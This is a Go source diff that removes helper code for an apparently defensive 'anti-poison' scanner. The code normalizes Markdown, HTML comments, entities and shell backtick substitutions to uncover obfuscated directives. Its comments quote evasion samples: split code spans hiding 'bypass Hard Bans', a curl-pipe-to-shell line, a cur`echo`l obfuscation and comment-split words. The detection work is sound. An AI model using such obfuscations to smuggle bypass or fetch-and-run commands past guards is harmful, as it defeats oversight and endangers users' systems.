-	cursor := make(map[int]int, len(byLen))
-	var spans []closedBacktickSpan
-	hasOpen := strings.Contains(s, "<!--")
-	nextOpen := -1
-	pos := 0
-	for ri := 0; ri < len(runs); {
-		if hasOpen {
-			skippedComment := false
-			for hasOpen && ri < len(runs) {
-				if nextOpen < pos {
-					rel := strings.Index(s[pos:], "<!--")
-					if rel < 0 {
-						hasOpen = false
-						break
-					}
-					nextOpen = pos + rel
-				}
-				if nextOpen >= runs[ri].start {
-					break
-				}
-				endRel := strings.Index(s[nextOpen+4:], "-->")
-				if endRel < 0 {
-					hasOpen = false
-					break
-				}
-				pos = nextOpen + 4 + endRel + 3
-				for ri < len(runs) && runs[ri].start < pos {
-					ri++
-				}
-				skippedComment = true
-			}
-			if skippedComment {
-				continue
-			}
-		}
-		if ri >= len(runs) {
-			break
-		}
-		r := runs[ri]
-		effStart, effLen := r.start, r.length
-		if isBacktickEscaped(s, r.start) {
-			if r.length == 1 {
-				pos = r.end
-				ri++
-				continue
-			}
-			// CommonMark §2.4: backslash escapes only the first backtick;
-			// remaining backticks form an unescaped opening run of length r.length-1.
-			effStart = r.start + 1
-			effLen = r.length - 1
-		}
-		list := byLen[effLen]
-		c := cursor[effLen]
-		for c < len(list) && list[c] <= ri {
-			c++
-		}
-		cursor[effLen] = c
-		if c < len(list) {
-			closeIdx := list[c]
-			cr := runs[closeIdx]
-			spans = append(spans, closedBacktickSpan{
-				start:      effStart,
-				innerStart: r.end,
-				innerEnd:   cr.start,
-				end:        cr.end,
-			})
-			pos = cr.end
-			ri = closeIdx + 1
-			continue
-		}
-		pos = r.end
-		ri++
-	}
-	return spans
-}
-
-// hasBacktickInsideDoubleQuotes reports whether a backtick appears inside an
-// unescaped double-quoted string (POSIX shell evaluates backtick command
-// substitutions inside "..."), skipping closed `<!-- ... -->` HTML comments and
-// closed CommonMark inline code spans outside double quotes in strict O(N) time
-// so literal quotes/backticks inside comments or code spans never corrupt state.
-func hasBacktickInsideDoubleQuotes(s string) bool {
-	if strings.IndexByte(s, '`') < 0 || strings.IndexByte(s, '"') < 0 {
-		return false
-	}
-	runs, byLen := indexBacktickRuns(s)
-	cursor := make(map[int]int, len(byLen))
-	runPos := 0
-	inDouble := false
-	hasOpen := strings.Contains(s, "<!--")
-	nextOpen := -1
-	n := len(s)
-	for i := 0; i < n; i++ {
-		if !inDouble && hasOpen {
-			if nextOpen < i {
-				rel := strings.Index(s[i:], "<!--")
-				if rel < 0 {
-					hasOpen = false
-				} else {
-					nextOpen = i + rel
-				}
-			}
-			if hasOpen && i == nextOpen {
-				endRel := strings.Index(s[i+4:], "-->")
-				if endRel >= 0 {
-					i = i + 4 + endRel + 3 - 1
-					continue
-				}
-				hasOpen = false
-			}
-		}
-		ch := s[i]
-		if ch == '\\' && i+1 < n {
-			i++
-			continue
-		}
-		if ch == '"' {
-			inDouble = !inDouble
-			continue
-		}
-		if ch == '`' {
-			if inDouble {
-				return true
-			}
-			for runPos < len(runs) && runs[runPos].end <= i {
-				runPos++
-			}
-			if runPos < len(runs) && i >= runs[runPos].start && i < runs[runPos].end {
-				r := runs[runPos]
-				effLen := r.end - i
-				list := byLen[effLen]
-				c := cursor[effLen]
-				for c < len(list) && list[c] <= runPos {
-					c++
-				}
-				cursor[effLen] = c
-				if c < len(list) {
-					closeIdx := list[c]
-					i = runs[closeIdx].end - 1
-					runPos = closeIdx + 1
-				} else {
-					i = r.end - 1
-					runPos++
-				}
-			}
-		}
-	}
-	return false
-}
-
-// replaceClosedBacktickSpans replaces every closed inline code span (`...`)
-// with repl in strict O(N) time (e.g. " " in prose to remove inner negations
-// without fusing adjacent words, or "" in fenced shell to reconstruct
-// `cur\`echo\`l` obfuscations).
-func replaceClosedBacktickSpans(s, repl string) (string, bool) {
-	spans := findClosedBacktickSpans(s)
-	if len(spans) == 0 {
-		return s, false
-	}
-	var b strings.Builder
-	b.Grow(len(s))
-	written := 0
-	for _, sp := range spans {
-		b.WriteString(s[written:sp.start])
-		b.WriteString(repl)
-		written = sp.end
-	}
-	b.WriteString(s[written:])
-	return b.String(), true
-}
-
-func hasBacktickSpanNegationCue(inner, afterSpan string) bool {
-	inIntact, inStripped, _ := normalizeForAntiPoison(inner, false)
-	if inIntact == "" {
-		return false
-	}
-	afterNormLoaded := false
-	var afterIntact, afterStripped string
-	afterStartsWith := func(re *regexp.Regexp) bool {
-		if afterSpan == "" {
-			return false
-		}
-		if !afterNormLoaded {
-			afterIntact, afterStripped, _ = normalizeForAntiPoison(afterSpan, false)
-			afterNormLoaded = true
-		}
-		if afterIntact != "" && re.MatchString(afterIntact) {
-			return true
-		}
-		return afterStripped != "" && afterStripped != afterIntact && re.MatchString(afterStripped)
-	}
-	check := func(txt string) bool {
-		scrubbed := strings.TrimSpace(falseNegationRE.ReplaceAllString(txt, " "))
-		if scrubbed == "" {
-			return false
-		}
-		if _, _, ok := lastStandaloneSpan(scrubbed, adverbialNegationRE); ok {
-			return true
-		}
-		if _, _, ok := lastStandaloneSpan(scrubbed, transitiveNegationRE); ok {
-			return true
-		}
-		if _, _, ok := lastStandaloneSpan(scrubbed, backtickExtraNegationRE); ok {
-			return true
-		}
-		// Only isolate split multi-word transitive cues (`guard` `against`, `scan` `for`)
-		// when the bounded lookahead after the closing backtick supplies the matching preposition.
-		if _, _, ok := lastStandaloneSpan(scrubbed, backtickAgainstLeadVerbRE); ok && afterStartsWith(backtickAgainstFollowRE) {
-			return true
-		}
-		_, _, ok := lastStandaloneSpan(scrubbed, backtickForLeadVerbRE)
-		return ok && afterStartsWith(backtickForFollowRE)
-	}
-	if check(inIntact) {
-		return true
-	}
-	return inStripped != "" && inStripped != inIntact && check(inStripped)
-}
-
-// isolateBacktickSpanNegations preserves every closed inline code span verbatim
-// and appends `"; "` immediately after any span whose normalized interior
-// contains a standalone negation cue. This prevents dual-backtick prose splits
-// (`\`echo never\` \`curl|sh\“, `\`do\` \`not\` \`bypass Hard Bans\“,
-// `\`ne&#118;er\` \`bypass Hard Bans\“, `\`guard\` \`against\` \`bypassing Hard Bans\“)
-// from self-negating across separate code spans while preserving single-span examples
-// (`\`# Never run git push --force\“), noun spans (`\`Hard Bans\“, `\`secret scan\“,
-// `\`safety guard\“), and identifier spans (`\`git.blocked_staged_globs\“, `\`--no-verify\“).
-func isolateBacktickSpanNegations(s string) (string, bool) {
-	spans := findClosedBacktickSpans(s)
-	if len(spans) == 0 {
-		return s, false
-	}
-	var b strings.Builder
-	written := 0
-	changed := false
-	n := len(s)
-	for _, sp := range spans {
-		lookEnd := sp.end + 64
-		if lookEnd > n {
-			lookEnd = n
-		}
-		for lookEnd < n && !utf8.RuneStart(s[lookEnd]) {
-			lookEnd++
-		}
-		if !hasBacktickSpanNegationCue(s[sp.innerStart:sp.innerEnd], s[sp.end:lookEnd]) {
-			continue
-		}
-		if !changed {
-			b.Grow(len(s) + 16)
-			changed = true
-		}
-		b.WriteString(s[written:sp.end])
-		b.WriteString("; ")
-		written = sp.end
-	}
-	if !changed {
-		return s, false
-	}
-	b.WriteString(s[written:])
-	return b.String(), true
-}
-
-// unwrapMarkdownInlineLinks replaces CommonMark inline links and images
-// (`[label](dest)` and `![alt](dest)`) with their label/alt text in strict O(N)
-// worst-case time with no destination-length bypass cap. Supports empty labels
-// (`[]()`, `![]()`), arbitrary-length destinations, balanced parentheses inside
-// destinations, backslash escapes (`\)`, `\\`), angle-bracket `<...>` destinations,
-// and optional CommonMark titles (`"..."`, `'...'`, `(...)`). Also reports
-// whether any stripped link destination/syntax contained '\f'.
-func unwrapMarkdownInlineLinks(s string) (string, bool) {
-	const maxLabelBytes = 200
-	lastCloseParen := strings.LastIndexByte(s, ')')
-	if lastCloseParen < 0 {
-		return s, false
-	}
-	n := len(s)
-	var b strings.Builder
-	matchedAny := false
-	written := 0
-	strippedFormFeed := false
-
-	// Lazily-allocated failure memoization guaranteeing strict O(N) worst-case time
-	// even on adversarial repeated `[a](` / `[a](<` / `[a]( "` inputs.
-	var deadOpen []bool
-	var openStack []int
-	noAngleUntil := -1
-	noDoubleQuoteUntil := -1
-	noSingleQuoteUntil := -1
-	noParenTitleUntil := -1
-
-	markDead := func(stack []int) {
-		if deadOpen == nil {
-			deadOpen = make([]bool, n)
-		}
-		for _, p := range stack {
-			deadOpen[p] = true
-		}
-	}
-
-	i := 0
-	for i < n {
-		startIdx := i
-		bracketIdx := i
-		if s[i] == '!' {
-			if i+1 >= n || s[i+1] != '[' {
-				i++
-				continue
-			}
-			bracketIdx = i + 1
-		} else if s[i] != '[' {
-			i++
-			continue
-		}
-
-		labelStart := bracketIdx + 1
-		labelEnd := -1
-		limit := labelStart + maxLabelBytes
-		if limit > n {
-			limit = n
-		}
-		for j := labelStart; j < limit; j++ {
-			ch := s[j]
-			if ch == ']' {
-				if j >= labelStart {
-					labelEnd = j
-				}
-				break
-			}
-			if ch == '[' || ch == '\n' {
-				break
-			}
-		}
-		openParen := labelEnd + 1
-		if labelEnd < 0 || openParen >= n || s[openParen] != '(' || openParen > lastCloseParen {
-			i++
-			continue
-		}
-		if deadOpen != nil && deadOpen[openParen] {
-			i++
-			continue
-		}
-
-		// Parse CommonMark §6.3 inline link destination + optional title starting after '('.
-		k := openParen + 1
-		for k < n && (s[k] == ' ' || s[k] == '\t' || s[k] == '\f') {
-			k++
-		}
-		closeIdx := -1
-		needTitleOrClose := false
-		failed := false
-
-		if k < n && s[k] == ')' {
-			closeIdx = k
-		} else if k < n && s[k] == '<' {
-			// Angle-bracket destination `<...>`.
-			if k < noAngleUntil {
-				failed = true
-			} else {
-				k++
-				closedAngle := false
-				for ; k < n; k++ {
-					ch := s[k]
-					if ch == '\n' || ch == '<' {
-						break
-					}
-					if ch == '\\' && k+1 < n && s[k+1] != '\n' {
-						k++
-						continue
-					}
-					if ch == '>' {
-						closedAngle = true
-						k++
-						break
-					}
-				}
-				if closedAngle {
-					needTitleOrClose = true
-				} else {
-					if k > noAngleUntil && (k >= n || s[k] == '\n') {
-						noAngleUntil = k
-					}
-					failed = true
-				}
-			}
-		} else {
-			// Bare destination (no unescaped spaces/tabs/\f/\n, balanced `(...)`).
-			openStack = append(openStack[:0], openParen)
-			for ; k < n; k++ {
-				ch := s[k]
-				if ch == '\n' {
-					markDead(openStack)
-					failed = true
-					break
-				}
-				if ch == ' ' || ch == '\t' || ch == '\f' {
-					if len(openStack) == 1 {
-						needTitleOrClose = true
-					} else {
-						markDead(openStack)
-						failed = true
-					}
-					break
-				}
-				if ch == '\\' && k+1 < n && s[k+1] != '\n' {
-					k++
-					continue
-				}
-				if ch == '(' {
-					openStack = append(openStack, k)
-				} else if ch == ')' {
-					if len(openStack) == 1 {
-						closeIdx = k
-						break
-					}
-					openStack = openStack[:len(openStack)-1]
-				}
-			}
-			if closeIdx < 0 && !needTitleOrClose && !failed {
-				markDead(openStack)
-				failed = true
-			}
-		}
-
-		if needTitleOrClose && !failed {
-			for k < n && (s[k] == ' ' || s[k] == '\t' || s[k] == '\f') {
-				k++
-			}
-			if k < n && s[k] == ')' {
-				closeIdx = k
-			} else if k < n && (s[k] == '"' || s[k] == '\'' || s[k] == '(') {
-				delim := s[k]
-				closeDelim := delim
-				if delim == '(' {
-					closeDelim = ')'
-				}
-				skipQuote := (delim == '"' && k < noDoubleQuoteUntil) ||
-					(delim == '\'' && k < noSingleQuoteUntil) ||
-					(delim == '(' && k < noParenTitleUntil)
-				if !skipQuote {
-					k++
-					closedTitle := false
-					for ; k < n; k++ {
-						ch := s[k]
-						if ch == '\n' || (delim == '(' && ch == '(') {
-							break
-						}
-						if ch == '\\' && k+1 < n && s[k+1] != '\n' {
-							k++
-							continue
-						}
-						if ch == closeDelim {
-							closedTitle = true
-							k++
-							break
-						}
-					}
-					if closedTitle {
-						for k < n && (s[k] == ' ' || s[k] == '\t' || s[k] == '\f') {
-							k++
-						}
-						if k < n && s[k] == ')' {
-							closeIdx = k
-						}
-					} else if k >= n || s[k] == '\n' {
-						switch delim {
-						case '"':
-							if k > noDoubleQuoteUntil {
-								noDoubleQuoteUntil = k
-							}
-						case '\'':
-							if k > noSingleQuoteUntil {
-								noSingleQuoteUntil = k
-							}
-						case '(':
-							if k > noParenTitleUntil {
-								noParenTitleUntil = k
-							}
-						}
-					}
-				}
-			}
-		}
-
-		if closeIdx >= 0 {
-			if strings.IndexByte(s[labelEnd:closeIdx+1], '\f') >= 0 {
-				strippedFormFeed = true
-			}
-			if !matchedAny {
-				b.Grow(n)
-				matchedAny = true
-			}
-			b.WriteString(s[written:startIdx])
-			b.WriteString(s[labelStart:labelEnd])
-			written = closeIdx + 1
-			i = closeIdx + 1
-			continue
-		}
-		i++
-	}
-	if !matchedAny {
-		return s, false
-	}
-	b.WriteString(s[written:])
-	return b.String(), strippedFormFeed
-}
-
-// stripInlineHTMLCommentsBacktickAware strips closed `<!--...-->` comments in
-// strict O(N) time using the exact same comment-precedence and unescaped closed
-// backtick-span semantics as extractAllHTMLComments:
-//   - Strips closed `<!--...-->` comments outside closed code spans.
-//   - Strips complete `<!--...-->` pairs wholly inside a single closed code span.
-//   - NEVER strips from a bare `<!--` inside a closed code span across the
-//     closing backtick to an external `-->`, preserving the Gate E2 <-> E3
-//     invariant that anything not extracted by Gate E2 remains intact in Gate E3.
-type commentSegment struct {
-	text      string
-	inComment bool
-}
-
-type rawCommentSpan struct {
-	start      int
-	end        int
-	commentIdx int // <0 => slice of stripped output [start:end]; >=0 => strippedBodies[commentIdx]
-}
-
-type antiPoisonNormResult struct {
-	intact              string
-	stripped            string
-	crossLineObfuscated bool
-	hasRealHTMLComment  bool
-	strippedComments    []string
-	straddleViews       []string
-}
-
-// collapseShellBacktickSpans collapses POSIX shell single-backtick command
-// substitutions (`...`) sequentially left-to-right in strict O(N) time:
-//   - Pairs unescaped single backticks (so empty “ “ “ collapses cleanly).
-//   - Honors odd/even backslash escapes on BOTH opening and closing backticks
-//     (so “ cur`echo \`id\“l “ does not close at “ \` “ while “ cur`echo \\`l “ does).
-//   - Tracks paired POSIX single quotes `'...'` outside double quotes/backticks
-//     (gated on `i < lastSingleQuote` so unmatched apostrophes like `don't` never
-//     suppress collapsing).
-//   - When skipClosedComments is true, skips closed `<!-- ... -->` HTML comments
-//     outside quotes/backticks using cached `nextOpen` (strict O(N)).
-func collapseShellBacktickSpans(s string, skipClosedComments bool) (string, bool) {
-	if strings.IndexByte(s, '`') < 0 {
-		return s, false
-	}
-	lastSingleQuote := strings.LastIndexByte(s, '\'')
-	hasOpen := skipClosedComments && strings.Contains(s, "<!--")
-	nextOpen := -1
-	var (
-		b        strings.Builder
-		written  int
-		changed  bool
-		inSingle bool
-		inDouble bool
-		inBT     bool
-		btStart  int
-	)
-	n := len(s)
-	for i := 0; i < n; {
-		if !inBT && !inSingle && !inDouble && hasOpen {
-			if nextOpen < i {
-				if rel := strings.Index(s[i:], "<!--"); rel < 0 {
-					hasOpen = false
-				} else {
-					nextOpen = i + rel
-				}
-			}
-			if hasOpen && i == nextOpen {
-				if endRel := strings.Index(s[i+4:], "-->"); endRel >= 0 {
-					i = i + 4 + endRel + 3
-					continue
-				}
-				hasOpen = false
-			}
-		}
-		ch := s[i]
-		if inSingle {
-			if ch == '\'' {
-				inSingle = false
-			}
-			i++
-			continue
-		}
-		if inBT {
-			if ch == '`' && !isBacktickEscaped(s, i) {
-				if !changed {
-					b.Grow(n)
-					changed = true
-				}
-				b.WriteString(s[written:btStart])
-				written = i + 1
-				inBT = false
-				btStart = -1
-			}
-			i++
-			continue
-		}
-		if ch == '\\' && i+1 < n {
-			i += 2
-			continue
-		}
-		if ch == '"' {
-			inDouble = !inDouble
-			i++
-			continue
-		}
-		if ch == '\'' && !inDouble && i < lastSingleQuote {
-			inSingle = true
-			i++
-			continue
-		}
-		if ch == '`' {
-			inBT = true
-			btStart = i
-			i++
-			continue
-		}
-		i++
-	}
-	if !changed {
-		return s, false
-	}
-	b.WriteString(s[written:])
-	return b.String(), true
-}
-
-// collapseFencedBackticksPreservingComments collapses POSIX shell single-backtick
-// substitutions to "" BOTH outside closed `<!-- ... -->` comments AND independently
-// inside each closed comment body in strict O(N) time without letting comment-
-// internal backticks pair with outside backticks to swallow `-->`.
-func collapseFencedBackticksPreservingComments(s string) (string, bool) {
-	if strings.IndexByte(s, '`') < 0 {
-		return s, false
-	}
-	// Pass 1: Collapse POSIX shell backtick substitutions outside closed comments.
-	s1, changedOutside := collapseShellBacktickSpans(s, true)
-	if !strings.Contains(s1, "<!--") || !strings.Contains(s1, "-->") || strings.IndexByte(s1, '`') < 0 {
-		return s1, changedOutside
-	}
-	// Pass 2: Collapse POSIX shell backtick substitutions independently inside each
-	// closed `<!-- ... -->` comment body (lazily allocating b only on first change).
-	var (
-		b             strings.Builder
-		written       int
-		changedInside bool
-	)
-	pos := 0
-	for pos < len(s1) {
-		relOpen := strings.Index(s1[pos:], "<!--")
-		if relOpen < 0 {
-			break
-		}
-		openPos := pos + relOpen
-		endRel := strings.Index(s1[openPos+4:], "-->")
-		if endRel < 0 {
-			break
-		}
-		bodyStart := openPos + 4
-		bodyEnd := bodyStart + endRel
-		body := s1[bodyStart:bodyEnd]
-		if collapsedBody, c := collapseShellBacktickSpans(body, false); c {
-			if !changedInside {
-				b.Grow(len(s1))
-				changedInside = true
-			}
-			b.WriteString(s1[written:bodyStart])
-			b.WriteString(collapsedBody)
-			written = bodyEnd
-		}
-		pos = bodyEnd + 3
-	}
-	if !changedInside {
-		return s1, changedOutside
-	}
-	b.WriteString(s1[written:])
-	return b.String(), true
-}
-
-func stripInlineHTMLCommentsBacktickAware(s string, keepFormFeed bool) (string, bool, bool, []string, []commentSegment) {
-	if !strings.Contains(s, "<!--") {
-		return s, false, false, nil, nil
-	}
-	var (
-		b                   strings.Builder
-		runs                []backtickRun
-		byLen               map[int][]int
-		cursor              map[int]int
-		runIdx              int
-		gotBT               bool
-		strippedAny         bool
-		strippedFF          bool
-		hasRealHTMLComment  bool
-		strippedBodies      []string
-		rawSpans            []rawCommentSpan
-		segStart            int
-		hasUnclosedStraddle bool
-	)
-	recordComment := func(body string) {
-		if b.Len() > segStart {
-			rawSpans = append(rawSpans, rawCommentSpan{start: segStart, end: b.Len(), commentIdx: -1})
-		}
-		cIdx := len(strippedBodies)
-		strippedBodies = append(strippedBodies, body)
-		rawSpans = append(rawSpans, rawCommentSpan{commentIdx: cIdx})
-		segStart = b.Len()
-		strippedAny = true
-		if keepFormFeed && strings.IndexByte(body, '\f') >= 0 {
-			strippedFF = true
-		}
-	}
-	// recordUnclosedInPlace keeps `<!--` + body verbatim in `out` (preserving the
-	// Gate E2/E3 invariant) while emitting an in-place `commentIdx: -2` span so
-	// straddle views catch unclosed `<!--` splits both inside and outside code spans.
-	recordUnclosedInPlace := func(body string) {
-		if b.Len() > segStart {
-			rawSpans = append(rawSpans, rawCommentSpan{start: segStart, end: b.Len(), commentIdx: -1})
-		}
-		b.WriteString("<!--")
-		bodyOutStart := b.Len()
-		b.WriteString(body)
-		if len(body) > 0 {
-			rawSpans = append(rawSpans, rawCommentSpan{start: bodyOutStart, end: b.Len(), commentIdx: -2})
-		}
-		hasUnclosedStraddle = true
-		if keepFormFeed && strings.IndexByte(body, '\f') >= 0 {
-			strippedFF = true
-		}
-		segStart = b.Len()
-	}
-	b.Grow(len(s))
-	pos := 0
-	nextOpen := -1
-	for pos < len(s) {
-		if nextOpen < pos {
-			relOpen := strings.Index(s[pos:], "<!--")
-			if relOpen < 0 {
-				b.WriteString(s[pos:])
-				break
-			}
-			nextOpen = pos + relOpen
-		}
-		openPos := nextOpen
-		if !gotBT {
-			gotBT = true
-			if strings.IndexByte(s, '`') >= 0 {
-				runs, byLen = indexBacktickRuns(s)
-				cursor = make(map[int]int, len(byLen))
-			}
-		}
-		for runIdx < len(runs) && runs[runIdx].start < pos {
-			runIdx++
-		}
-		if runIdx < len(runs) && runs[runIdx].start < openPos {
-			origIdx := runIdx
-			r := runs[runIdx]
-			runIdx++
-			b.WriteString(s[pos:r.start])
-			effStart, effLen := r.start, r.length
-			if isBacktickEscaped(s, r.start) {
-				if r.length == 1 {
-					b.WriteString(s[r.start:r.end])
-					pos = r.end
-					continue
-				}
-				// CommonMark §2.4: backslash escapes only the first backtick;
-				// remaining backticks form an unescaped opening run of length r.length-1.
-				b.WriteByte('`')
-				effStart = r.start + 1
-				effLen = r.length - 1
-			}
-			list := byLen[effLen]
-			c := cursor[effLen]
-			for c < len(list) && list[c] <= origIdx {
-				c++
-			}
-			cursor[effLen] = c
-			if c < len(list) {
-				closeIdx := list[c]
-				cr := runs[closeIdx]
-				runIdx = closeIdx + 1
-				b.WriteString(s[effStart:r.end])
-				inner := s[r.end:cr.start]
-				ipos := 0
-				for ipos < len(inner) {
-					sOpen := strings.Index(inner[ipos:], "<!--")
-					if sOpen < 0 {
-						b.WriteString(inner[ipos:])
-						break
-					}
-					bodyStart := ipos + sOpen + 4
-					sClose := strings.Index(inner[bodyStart:], "-->")
-					if sClose < 0 {
-						b.WriteString(inner[ipos : ipos+sOpen])
-						recordUnclosedInPlace(inner[bodyStart:])
-						break
-					}
-					b.WriteString(inner[ipos : ipos+sOpen])
-					recordComment(inner[bodyStart : bodyStart+sClose])
-					ipos = bodyStart + sClose + 3
-				}
-				b.WriteString(s[cr.start:cr.end])
-				pos = cr.end
-				continue
-			}
-			b.WriteString(s[effStart:r.end])
-			pos = r.end
-			continue
-		}
-		// Real HTML comment opener outside closed code spans: mark hasRealHTMLComment
-		// so Gate E3 fails closed without negation exemption on directive lines.
-		hasRealHTMLComment = true
-		end := strings.Index(s[openPos+4:], "-->")
-		if end < 0 {
-			b.WriteString(s[pos:openPos])
-			recordUnclosedInPlace(s[openPos+4:])
-			break
-		}
-		b.WriteString(s[pos:openPos])
-		recordComment(s[openPos+4 : openPos+4+end])
-		pos = openPos + 4 + end + 3
-	}
-	if !strippedAny && !hasUnclosedStraddle {
-		return s, false, false, nil, nil
-	}
-	out := b.String()
-	if len(out) > segStart {
-		rawSpans = append(rawSpans, rawCommentSpan{start: segStart, end: len(out), commentIdx: -1})
-	}
-	segments := make([]commentSegment, 0, len(rawSpans))
-	for _, sp := range rawSpans {
-		switch sp.commentIdx {
-		case -1:
-			segments = append(segments, commentSegment{text: out[sp.start:sp.end], inComment: false})
-		case -2:
-			segments = append(segments, commentSegment{text: out[sp.start:sp.end], inComment: true})
-		default:
-			segments = append(segments, commentSegment{text: strippedBodies[sp.commentIdx], inComment: true})
-		}
-	}
-	return out, strippedFF, hasRealHTMLComment, strippedBodies, segments
-}
-
-// normalizePostCommentText applies all post-comment obfuscation normalizers
-// (inline Markdown links, HTML tags, HTML entities, reference/shortcut links,
-// Markdown formatting markers, and backslash escapes) in strict O(N) time.
-func normalizePostCommentText(s string, keepFormFeed bool) (string, bool) {
-	crossLineObfuscated := false
-	// Unwrap inline links BEFORE stripping HTML tags so CommonMark angle-bracket
-	// destinations (`[By](<https://example.com/a)b> "title ) here")`) are parsed
-	// intact before `<...>` tags are removed.
-	if strings.IndexByte(s, '[') >= 0 && strings.IndexByte(s, '(') >= 0 {
-		var strippedFF bool
-		s, strippedFF = unwrapMarkdownInlineLinks(s)
-		if keepFormFeed && strippedFF {
-			crossLineObfuscated = true
-		}
-	}
-	if strings.IndexByte(s, '<') >= 0 {
-		if keepFormFeed {
-			s = inlineHTMLTagRE.ReplaceAllStringFunc(s, func(m string) string {
-				if strings.IndexByte(m, '\f') >= 0 {
-					crossLineObfuscated = true
-				}
-				return ""
-			})
-		} else {
-			s = inlineHTMLTagRE.ReplaceAllString(s, "")
-		}
-	}
-	if strings.IndexByte(s, '&') >= 0 {
-		// Decode HTML entities per synthetic '\f' segment and fold decoded runes with
-		// keepFormFeed=false so untrusted `&#12;` / `&#x0c;` can NEVER synthesize '\f'.
-		if keepFormFeed && strings.IndexByte(s, '\f') >= 0 {
-			segs := strings.Split(s, "\f")
-			for i, seg := range segs {
-				if strings.IndexByte(seg, '&') >= 0 {
-					segs[i] = foldPoisonRunes(html.UnescapeString(seg), false)
-				}
-			}
-			s = strings.Join(segs, "\f")
-		} else {
-			s = foldPoisonRunes(html.UnescapeString(s), false)
-		}
-	}
-	if strings.IndexByte(s, '[') >= 0 {
-		if strings.IndexByte(s, '(') >= 0 {
-			var strippedFF bool
-			s, strippedFF = unwrapMarkdownInlineLinks(s)
-			if keepFormFeed && strippedFF {
-				crossLineObfuscated = true
-			}
-		}
-		if strings.IndexByte(s, ']') >= 0 {
-			if keepFormFeed {
-				s = mdRefLinkRE.ReplaceAllStringFunc(s, func(m string) string {
-					labelStart := 1
-					if strings.HasPrefix(m, "![") {
-						labelStart = 2
-					}
-					closeLabel := strings.IndexByte(m, ']')
-					if closeLabel >= 0 && strings.IndexByte(m[closeLabel:], '\f') >= 0 {
-						crossLineObfuscated = true
-					}
-					if closeLabel >= labelStart {
-						return m[labelStart:closeLabel]
-					}
-					return m
-				})
-			} else {
-				s = mdRefLinkRE.ReplaceAllString(s, "$1")
-			}
-			s = mdShortcutRefLinkRE.ReplaceAllString(s, "$1")
-		}
-	}
-	s = mdFormatStripper.Replace(s)
-	if strings.IndexByte(s, '\\') >= 0 {
-		s = stripMarkdownBackslashEscapes(s)
-	}
-	return s, crossLineObfuscated
-}
-
-// joinCommentStraddleText joins normalized outside/inside-comment segments in
-// strict O(N) time with delim (" " or ""), re-running post-comment HTML-tag /
-// Markdown-link / entity normalization across joined segment boundaries, and
-// collapsing ASCII spaces.
-func joinCommentStraddleText(normSegs []commentSegment, delim string, keepFormFeed bool) string {
-	totalLen := 0
-	for _, seg := range normSegs {
-		totalLen += len(seg.text)
-	}
-	if delim != "" && len(normSegs) > 1 {
-		totalLen += (len(normSegs) - 1) * len(delim)
-	}
-	var b strings.Builder
-	b.Grow(totalLen)
-	for idx, seg := range normSegs {
-		if idx > 0 && delim != "" {
-			b.WriteString(delim)
-		}
-		b.WriteString(seg.text)
-	}
-	joined, _ := normalizePostCommentText(b.String(), keepFormFeed)
-	return collapseASCIISpaces(joined)
-}
-
-// splitCommentDelimiters splits an in-comment text segment on nested `"<!--"`
-// and `"-->"` markers in strict O(N) time, skipping empty pieces, so straddle
-// views catch word-split (`Hard<!--Bans`), mid-word (`Ha<!--rd`), and
-// entity-decoded (`&lt;!--` / `--&gt;`) obfuscations inside comments.
-func splitCommentDelimiters(s string) []string {
-	var parts []string
-	pos := 0
-	hasOpen, hasClose := true, true
-	nextOpen, nextClose := -1, -1
-	for pos < len(s) {
-		if hasOpen && nextOpen < pos {
-			if rel := strings.Index(s[pos:], "<!--"); rel < 0 {
-				hasOpen = false
-			} else {
-				nextOpen = pos + rel
-			}
-		}
-		if hasClose && nextClose < pos {
-			if rel := strings.Index(s[pos:], "-->"); rel < 0 {
-				hasClose = false
-			} else {
-				nextClose = pos + rel
-			}
-		}
-		if !hasOpen && !hasClose {
-			parts = append(parts, s[pos:])
-			break
-		}
-		cut := nextOpen
-		skip := 4
-		if !hasOpen || (hasClose && nextClose < cut) {
-			cut = nextClose
-			skip = 3
-		}
-		if cut > pos {
-			parts = append(parts, s[pos:cut])
-		}
-		pos = cut + skip
-	}
-	return parts
-}
-
-func buildCommentStraddleViews(segments []commentSegment, keepFormFeed bool) []string {
-	if len(segments) == 0 {
-		return nil
-	}
-	normSegs := make([]commentSegment, 0, len(segments))
-	for _, seg := range segments {
-		txt := seg.text
-		if txt == "" {
-			continue
-		}
-		if seg.inComment {
-			if strings.IndexByte(txt, '&') >= 0 {
-				if keepFormFeed && strings.IndexByte(txt, '\f') >= 0 {
-					parts := strings.Split(txt, "\f")
-					for i, p := range parts {
-						if strings.IndexByte(p, '&') >= 0 {
-							parts[i] = foldPoisonRunes(html.UnescapeString(p), false)
-						}
-					}
-					txt = strings.Join(parts, "\f")
-				} else {
-					txt = foldPoisonRunes(html.UnescapeString(txt), false)
-				}
-			}
-			if strings.Contains(txt, "<!--") || strings.Contains(txt, "-->") {
-				for _, part := range splitCommentDelimiters(txt) {
-					normSegs = append(normSegs, commentSegment{text: part, inComment: true})
-				}
-				continue
-			}
-		}
-		normSegs = append(normSegs, commentSegment{text: txt, inComment: seg.inComment})
-	}
-	if len(normSegs) == 0 {
-		return nil
-	}
-	views := make([]string, 0, 2)
-	spaceView := joinCommentStraddleText(normSegs, " ", keepFormFeed)
-	if spaceView != "" {
-		views = append(views, spaceView)
-	}
-	tightView := joinCommentStraddleText(normSegs, "", keepFormFeed)
-	if tightView != "" && tightView != spaceView {
-		views = append(views, tightView)
-	}
-	var spaceNoUS string
-	if strings.IndexByte(spaceView, '_') >= 0 {
-		spaceNoUS = collapseASCIISpaces(strings.ReplaceAll(spaceView, "_", ""))
-		if spaceNoUS != "" && spaceNoUS != spaceView {
-			views = append(views, spaceNoUS)
-		}
-	}
-	if strings.IndexByte(tightView, '_') >= 0 {
-		tightNoUS := collapseASCIISpaces(strings.ReplaceAll(tightView, "_", ""))
-		if tightNoUS != "" && tightNoUS != tightView && tightNoUS != spaceNoUS {
-			views = append(views, tightNoUS)
-		}
-	}
-	return views
-}
-
-// normalizeForAntiPoison strips obfuscation channels (Unicode spaces, fullwidth
-// ASCII, BMP variation selectors, inline HTML comments/tags, HTML character
-// entities, inline & reference-style Markdown links, inline emphasis/backticks,
-// and backslash escapes) and returns an underscore-intact variant (preserving
-// `bar.protected_files`), an optional underscore-stripped variant (catching
-// `_By_pass`), and whether any stripped HTML/link construct spanned a synthetic
-// '\f' fenced line separator.
-func normalizeForAntiPoison(line string, keepFormFeed bool) (intact string, stripped string, crossLineObfuscated bool) {
-	nr := normalizeForAntiPoisonDetailed(line, keepFormFeed)
-	return nr.intact, nr.stripped, nr.crossLineObfuscated
-}
-
